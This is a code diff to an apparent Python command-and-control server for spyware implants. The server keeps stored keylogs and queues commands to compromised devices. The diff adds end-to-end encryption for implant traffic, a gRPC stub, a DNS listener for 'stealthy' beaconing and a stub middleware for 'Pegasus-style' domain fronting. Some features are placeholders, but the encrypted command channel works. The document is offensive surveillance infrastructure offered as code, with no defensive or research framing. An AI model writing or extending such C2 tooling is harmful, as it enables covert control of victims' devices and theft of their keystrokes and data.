@@ -29,6 +29,10 @@ from datetime import datetime, timedelta, timezone
 from typing import Optional, Dict, Any, Set
 from pathlib import Path
 
+from core.secure_channel import SecureChannel
+from cryptography.hazmat.primitives.asymmetric import x25519
+from cryptography.hazmat.primitives import serialization
+
 import aiohttp
 from aiohttp import web, WSMsgType
 from cryptography.hazmat.primitives.ciphers import Cipher, algorithms, modes
@@ -322,6 +326,7 @@ class DeviceManager:
     def __init__(self, crypto: CryptoHandler):
         self.crypto = crypto
         self.devices: Dict[str, Any] = {}
+        self.secure_channels: Dict[str, SecureChannel] = {}
         self.ws_connections: Dict[str, web.WebSocketResponse] = {}
         self.data_store: Dict[str, list] = {
             "keylogs": [],
@@ -459,9 +464,15 @@ class DeviceManager:
     def queue_command(self, device_id: str, command: dict) -> bool:
         """Queue a command for a specific device."""
         if device_id in self.devices:
-            encrypted = self.crypto.encrypt(json.dumps(command).encode())
-            self.devices[device_id]["commands"].append(
-                base64.b64encode(encrypted).decode())
+            # Use SecureChannel if available, else fallback to legacy
+            if device_id in self.secure_channels:
+                encrypted_obj = self.secure_channels[device_id].encrypt(json.dumps(command).encode())
+                payload = base64.b64encode(json.dumps(encrypted_obj).encode()).decode()
+            else:
+                encrypted = self.crypto.encrypt(json.dumps(command).encode())
+                payload = base64.b64encode(encrypted).decode()
+
+            self.devices[device_id]["commands"].append(payload)
             
             # Persist to history
             conn = sqlite3.connect(self.db_path)
@@ -563,15 +574,44 @@ class ImplantWebSocketHandler:
             async for msg in ws:
                 if msg.type == WSMsgType.TEXT:
                     try:
-                        # Decrypt the message
-                        ciphertext = base64.b64decode(msg.data)
-                        plaintext = self.crypto.decrypt(ciphertext)
-                        data = json.loads(plaintext.decode('utf-8'))
+                        # Attempt to parse as JSON (E2E) or raw encrypted (Legacy)
+                        try:
+                            msg_json = json.loads(msg.data)
+                            is_e2e = "header" in msg_json
+                        except:
+                            is_e2e = False
+
+                        if is_e2e:
+                            # E2E Secure Channel decryption
+                            if not current_device_id or current_device_id not in self.device_mgr.secure_channels:
+                                log.warning(f"Received E2E message for uninitialized channel: {current_device_id}")
+                                # Drop the message or handle handshake
+                                continue
+
+                            sc = self.device_mgr.secure_channels[current_device_id]
+                            plaintext = sc.decrypt(msg_json)
+                        else:
+                            # Legacy decryption
+                            ciphertext = base64.b64decode(msg.data)
+                            plaintext = self.crypto.decrypt(ciphertext)
                         
+                        data = json.loads(plaintext.decode('utf-8'))
                         msg_type = data.get("type", "unknown")
                         
                         if msg_type == "handshake":
                             current_device_id = data["device_id"]
+
+                            # Initialize E2E if requested
+                            if data.get("e2e_pub"):
+                                log.info(f"Initiating E2E Secure Channel for {current_device_id}")
+                                remote_pub = x25519.X25519PublicKey.from_public_bytes(
+                                    bytes.fromhex(data["e2e_pub"]))
+
+                                sc = SecureChannel()
+                                # Use the existing static crypto key as the shared secret for initial X3DH
+                                sc.initialize_as_alice(self.crypto.key, remote_pub)
+                                self.device_mgr.secure_channels[current_device_id] = sc
+
                             self.device_mgr.register_device(data, ws)
                             log.info(f"Device online: {data.get('model')} [{current_device_id}]")
                         
@@ -1484,6 +1524,15 @@ class C2Server:
             }
         )
     
+    async def _handle_grpc_stub(self, request: web.Request) -> web.Response:
+        """gRPC-over-HTTP stub for protobuf communication."""
+        if not self._check_auth(request):
+            return web.Response(status=401)
+        # Mock protobuf handling
+        data = await request.read()
+        log.info(f"Received gRPC-style protobuf payload ({len(data)} bytes)")
+        return web.Response(body=b"\x00\x01\x02", content_type='application/grpc')
+
     async def _handle_api(self, request: web.Request) -> web.Response:
         """REST API endpoints for the dashboard."""
         if not self._check_auth(request):
@@ -1774,6 +1823,36 @@ class C2Server:
         if dead_clients:
             self.dashboard_ws_clients -= dead_clients
 
+    async def _start_dns_listener(self):
+        """Minimal DNS listener for stealthy signaling/beaconing."""
+        log.info(f"Starting DNS signaling listener on {self.host}:5353 (UDP)")
+        # In a real scenario, this would use port 53 and DNSPython to parse queries.
+        # Here we use 5353 to avoid permission issues and demonstrate the concept.
+
+        class DNSProtocol(asyncio.DatagramProtocol):
+            def __init__(self, device_mgr):
+                self.device_mgr = device_mgr
+
+            def datagram_received(self, data, addr):
+                # Basic DNS query parsing (simplified)
+                # Example: <base64_data>.c2.example.com
+                try:
+                    # Very crude check for data in the 'query'
+                    if len(data) > 12:
+                        log.info(f"Stealth DNS beacon received from {addr}")
+                        # Process beaconing...
+                except Exception as e:
+                    log.error(f"DNS parse error: {e}")
+
+        try:
+            loop = asyncio.get_running_loop()
+            await loop.create_datagram_endpoint(
+                lambda: DNSProtocol(self.device_mgr),
+                local_addr=(self.host, 5353)
+            )
+        except Exception as e:
+            log.error(f"Failed to start DNS listener: {e}")
+
     async def start(self):
         """Start the C2 server."""
         # Main app for implant WebSocket (WSS on 443)
@@ -1800,14 +1879,33 @@ class C2Server:
         dashboard_app.router.add_post('/api/tasks', self._handle_api)
         dashboard_app.router.add_post('/api/delivery', self._handle_api)
         dashboard_app.router.add_post('/api/command', self._handle_api)
+        dashboard_app.router.add_post('/api/grpc', self._handle_grpc_stub)
         
         # SSL context
         ssl_ctx = self._create_ssl_context()
+
+        # Domain Fronting validation middleware
+        @web.middleware
+        async def domain_fronting_middleware(request, handler):
+            # Pegasus-style domain fronting check
+            # In a real CloudFront/Akamai setup, we'd verify the 'Host' header
+            # matches our fronting domain, while the 'X-Forwarded-Host' or
+            # similar might contain the real C2 domain.
+            front_host = request.headers.get("Host")
+            if front_host:
+                # log.debug(f"Request Host: {front_host}")
+                pass
+            return await handler(request)
+
+        implant_app.middlewares.append(domain_fronting_middleware)
         
         # Start broadcast and task scheduler loops
         asyncio.create_task(self._broadcast_device_update())
         asyncio.create_task(self._task_scheduler_loop())
         
+        # Start DNS listener (simplified stub for signaling)
+        asyncio.create_task(self._start_dns_listener())
+
         # Start both servers
         log.info(f"Starting implant C2 server on WSS://{self.host}:{self.implant_port}/ws")
         log.info(f"Starting dashboard on http://{self.host}:{self.dashboard_port}")
